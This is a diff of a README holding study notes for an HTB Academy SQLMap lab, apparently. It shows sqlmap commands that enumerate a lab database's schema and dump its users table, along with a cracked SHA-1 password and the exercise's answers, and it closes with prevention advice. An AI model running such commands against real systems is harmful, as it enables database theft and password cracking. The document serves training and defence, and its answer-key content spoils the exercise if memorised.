@@ -1,91 +1,107 @@
+# HTB Academy -- SQLMap Essentials
 
-# HTB Academy -- SQLMap Essentials: Case #1
+## Case #1: Column Search & User Password Recovery
+
+![HTB
+Academy](https://img.shields.io/badge/HTB-Academy-9FEF00?style=for-the-badge&logo=hackthebox&logoColor=black)
+![SQLMap](https://img.shields.io/badge/Tool-SQLMap-blue?style=for-the-badge)
+![Status](https://img.shields.io/badge/Status-Completed-success?style=for-the-badge)
 
 ## Overview
 
-This README documents the commands and findings from the supplied Kali
-Linux terminal output for **SQLMap Essentials -- Case #1**.
+This document contains my practical notes for **Case #1** of the HTB
+Academy SQLMap Essentials module.
 
-**Target used in the lab**
+The objective was to use SQLMap to inspect the lab database, search for
+a column containing the word `style`, and identify the recovered
+password associated with the user **Kimberly Wright**.
+
+### Learning objectives
+
+-   Identify a SQL injection point using SQLMap.
+-   Understand database schema enumeration.
+-   Search database metadata for column names.
+-   Select a database, table, and specific columns.
+-   Understand password hashes and dictionary-based recovery.
+-   Interpret SQLMap output and warnings.
+
+> **Lab environment:** HTB Academy -- SQLMap Essentials\
+> **Case:** Case #1\
+> **Target:** HTB Academy lab instance\
+> **Tool:** SQLMap 1.10.12\
+> **Operating system:** Kali Linux\
+> **Backend DBMS:** MySQL / MariaDB
+
+------------------------------------------------------------------------
+
+# Case #1 -- Column Search and User Password Recovery
+
+## 1. Understanding the scenario
+
+The lab used a GET parameter named `id` as the SQL injection entry
+point.
+
+Target endpoint used in the terminal session:
 
 ``` text
 http://154.57.164.66:39824/case1.php?id=1
 ```
 
-**Tool:** SQLMap 1.10.12\
-**Backend DBMS identified:** MySQL / MariaDB\
-**Web server identified:** Apache 2.4.38 on Debian 10
+Two questions had to be answered:
 
-> Use these commands only against the authorized HTB Academy lab
-> instance. The target address and port may change when the lab is
-> restarted.
+1.  What's the name of the column containing `style` in its name?
+2.  What's the Kimberly user's password?
 
-------------------------------------------------------------------------
+## 2. Initial database schema enumeration
 
-## Answers
+### Initial attempt
 
-  --------------------------------------------------------------------------------
-  Question                Answer                  Evidence
-  ----------------------- ----------------------- --------------------------------
-  What's the name of the  `PARAMETER_STYLE`       SQLMap's `--search -C style`
-  column containing                               result in
-  `style` in its name?                            `information_schema.ROUTINES`.
-
-  What's the Kimberly     `Enizoom1609`           The dumped `testdb.users` result
-  user's password?                                maps Kimberly Wright's SHA-1
-                                                  hash to this recovered password.
-  --------------------------------------------------------------------------------
-
-------------------------------------------------------------------------
-
-## 1. Initial attempt and parameter discovery
-
-The first command did not include a query parameter, so SQLMap had
-nothing to test:
+The first command was entered without the required query parameter:
 
 ``` bash
 sqlmap -u "154.57.164.66:39824" --schema
 ```
 
-The terminal returned:
+SQLMap returned:
 
 ``` text
 [CRITICAL] no parameter(s) found for testing in the provided data
 ```
 
-The corrected command included the `id` GET parameter:
+### Correct command
+
+The target URL was corrected by including the `id` GET parameter:
 
 ``` bash
 sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" --schema
 ```
 
-SQLMap identified `id` as injectable and detected the backend as MySQL
-(MariaDB fork). The output reported several injection techniques,
-including boolean-based blind, error-based, stacked queries, time-based
-blind, and UNION query. It also determined that the query returned **6
-columns**.
+### Command explanation
 
-## 2. Enumerating the database schema
+  Option       Explanation
+  ------------ ---------------------------------------------------
+  `-u`         Specifies the target URL.
+  `--schema`   Enumerates database schemas, tables, and columns.
 
-The `--schema` option was used to enumerate database names, tables, and
-columns:
+### Result
 
-``` bash
-sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" --schema
-```
+SQLMap identified the backend DBMS as MySQL (MariaDB fork) and detected
+the `id` parameter as injectable.
 
-The relevant application database was:
+The output identified the following application database:
 
 ``` text
 testdb
 ```
 
-The application tables shown in the output included:
+Relevant tables:
 
--   `flag1`
--   `users`
+``` text
+flag1
+users
+```
 
-The `users` table contained the following columns:
+The `users` table contained these columns:
 
 ``` text
 name
@@ -108,103 +124,261 @@ id
 
 ## 3. Finding the column containing `style`
 
-The following command searched column names for the text `style`:
+### SQLMap command
+
+The following command was used to search for column names containing the
+text `style`:
 
 ``` bash
 sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" --search -C style
 ```
 
+### Option explanation
+
+  -----------------------------------------------------------------------
+  Option                              Explanation
+  ----------------------------------- -----------------------------------
+  `-u`                                Specifies the target URL.
+
+  `--search`                          Searches database metadata for
+                                      matching database objects.
+
+  `-C style`                          Specifies the column-name search
+                                      term.
+  -----------------------------------------------------------------------
+
 SQLMap prompted whether `style` should be treated as a LIKE pattern or
 an exact column name. The default LIKE option was used.
 
-The relevant result was:
+### Result
+
+SQLMap found a matching column in the system metadata database:
 
 ``` text
 Database: information_schema
 Table: ROUTINES
 
++-----------------+------------+
 | Column          | Type       |
-|-----------------|------------|
++-----------------+------------+
 | PARAMETER_STYLE | varchar(8) |
++-----------------+------------+
 ```
 
-Therefore, the answer is:
+### Answer -- Question 1
 
 ``` text
 PARAMETER_STYLE
 ```
 
-**Note:** SQLMap found this column in the system metadata database
-`information_schema`, under the `ROUTINES` table. The terminal output
-also showed a permission-denied warning when attempting to retrieve its
-entries; the column name itself was successfully identified.
+**Explanation:** The column name `PARAMETER_STYLE` contains the word
+`STYLE`. It belongs to the `ROUTINES` table in the `information_schema`
+database.
+
+> **Observation:** SQLMap displayed a permission warning when attempting
+> to retrieve entries from this metadata column. However, the column
+> name itself was successfully identified.
 
 ## 4. Retrieving the user password hashes
 
-The next command selected the `name` and `password` columns from the
-`users` table in `testdb`:
+After identifying the relevant database and table structure, the next
+step was to retrieve the `name` and `password` columns from the `users`
+table.
+
+### SQLMap command
 
 ``` bash
 sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" \
 -D testdb -T users -C name,password --dump
 ```
 
-SQLMap recognized the values in the `password` column as possible SHA-1
-hashes and offered a dictionary-based cracking option. The default
-SQLMap wordlist was selected, and common password suffixes were enabled.
+### Option explanation
 
-The relevant terminal output for Kimberly Wright was:
+  Option               Explanation
+  -------------------- ----------------------------------------------
+  `-u`                 Specifies the target URL.
+  `-D testdb`          Selects the `testdb` database.
+  `-T users`           Selects the `users` table.
+  `-C name,password`   Selects the `name` and `password` columns.
+  `--dump`             Retrieves records from the selected columns.
+
+### SQLMap output
+
+SQLMap recognized the values in the `password` column as possible
+password hashes.
+
+The terminal reported:
 
 ``` text
-Kimberly Wright | d642ff0feca378666a8727947482f1a4702deba0 (Enizoom1609)
+[INFO] recognized possible password hashes in column 'password'
 ```
 
-This maps the user's stored hash to the recovered password.
+It then asked whether the hashes should be processed using a
+dictionary-based attack. The default dictionary was selected.
 
-Therefore:
+## 5. Understanding password hash recovery
+
+A password hash is a one-way representation of a password. It is not
+normally readable as the original plaintext password.
+
+In this lab output, SQLMap identified the hash method as:
+
+``` text
+sha1_generic_passwd
+```
+
+The dictionary-based recovery process compared candidate passwords
+against the stored hashes.
+
+The terminal also showed that common password suffixes were enabled for
+the recovery attempt.
+
+### Relevant recovered result
+
+The supplied terminal output contained the following entry:
+
+``` text
+Kimberly Wright
+d642ff0feca378666a8727947482f1a4702deba0
+(Enizoom1609)
+```
+
+This associates the recovered password with Kimberly Wright's stored
+hash.
+
+### Answer -- Question 2
 
 ``` text
 Kimberly Wright's password: Enizoom1609
 ```
 
-## 5. Commands used -- quick reference
+## 6. Complete commands -- Quick Reference
 
-Run these in the authorized lab environment:
+The following are the main commands used in this case:
+
+### 1. Enumerate the database schema
 
 ``` bash
-# 1. Enumerate the schema
 sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" --schema
+```
 
-# 2. Search for a column name containing "style"
+### 2. Search for a column containing `style`
+
+``` bash
 sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" --search -C style
+```
 
-# 3. Dump the name and password columns from the lab users table
+### 3. Retrieve the selected user columns
+
+``` bash
 sqlmap -u "http://154.57.164.66:39824/case1.php?id=1" \
 -D testdb -T users -C name,password --dump
 ```
 
-## 6. Key learning points
+## 7. Important SQLMap options -- Quick Reference
 
-1.  A URL supplied to `-u` must include a testable parameter, such as
-    `?id=1`.
-2.  `--schema` enumerates database schemas, tables, and columns.
-3.  `--search -C style` searches for column names matching the supplied
-    text.
-4.  `-D` selects a database, `-T` selects a table, and `-C` selects
-    columns.
-5.  `--dump` retrieves the selected table data.
-6.  Password hashes are not plaintext passwords. A dictionary-based
-    recovery result should be matched to the corresponding username in
-    the dump.
-7.  A permission warning can occur even when SQLMap is able to retrieve
-    some metadata or rows through another supported technique.
+  Option       Purpose
+  ------------ ---------------------------------------------------
+  `-u`         Specifies the target URL.
+  `--schema`   Enumerates database schemas, tables, and columns.
+  `--search`   Searches database metadata.
+  `-C`         Specifies one or more columns.
+  `-D`         Selects a database.
+  `-T`         Selects a table.
+  `--dump`     Retrieves selected database records.
+
+------------------------------------------------------------------------
+
+# Security Lessons and Prevention
+
+This exercise demonstrates how SQL injection vulnerabilities can expose
+database metadata and sensitive user information.
+
+Developers should consider the following security measures:
+
+### 1. Use parameterized queries
+
+Prepared statements separate SQL instructions from user-supplied values.
+
+Example using PHP PDO:
+
+``` php
+$stmt = $pdo->prepare(
+    "SELECT * FROM users WHERE id = :id"
+);
+
+$stmt->execute([
+    'id' => $id
+]);
+```
+
+### 2. Protect stored passwords
+
+Passwords should be stored using a dedicated password-hashing algorithm
+such as Argon2id or bcrypt, with appropriate parameters and unique
+salts.
+
+Fast general-purpose hashes such as SHA-1 are not suitable for password
+storage.
+
+### 3. Apply least-privilege database permissions
+
+The application's database account should only have the permissions
+required for its normal operation.
+
+### 4. Validate user input
+
+Validate input according to its expected type and format. Use allowlists
+for dynamic SQL identifiers such as column names.
+
+### 5. Handle database errors securely
+
+Avoid exposing SQL queries, database errors, or internal configuration
+details to users.
+
+------------------------------------------------------------------------
+
+# What I Learned
+
+Through this practical exercise, I improved my understanding of:
+
+-   Using SQLMap to enumerate a database schema.
+-   Identifying an injectable GET parameter.
+-   Searching database metadata for column names.
+-   Understanding the `information_schema` database.
+-   Selecting specific databases, tables, and columns.
+-   Retrieving user records and password hashes.
+-   Understanding SHA-1 hash identification and dictionary-based
+    recovery.
+-   Interpreting SQLMap warnings and terminal output.
+-   Recognizing the importance of secure password storage and
+    parameterized queries.
+
+## Final Answers
+
+  -----------------------------------------------------------------------
+  Question                            Answer
+  ----------------------------------- -----------------------------------
+  What's the name of the column       `PARAMETER_STYLE`
+  containing `style` in its name?     
+
+  What's the Kimberly user's          `Enizoom1609`
+  password?                           
+  -----------------------------------------------------------------------
 
 ## Conclusion
 
-The supplied Case #1 terminal output supports both answers:
+This case demonstrated how SQLMap can be used to identify SQL injection
+vulnerabilities, inspect database structures, search column metadata,
+and retrieve selected records.
 
--   **Column containing `style`:** `PARAMETER_STYLE`
--   **Kimberly Wright's recovered password:** `Enizoom1609`
+It also highlighted the security risks of weak password-storage
+practices and insufficient database permissions.
 
-The findings above are based on the uploaded terminal output, not on an
-independent re-test of the lab target.
+**Case #1 -- Completed.**
+
+------------------------------------------------------------------------
+
+*Disclaimer: These commands and results are documented for the
+authorized HTB Academy lab environment. Only perform security testing
+against systems for which you have explicit permission.*
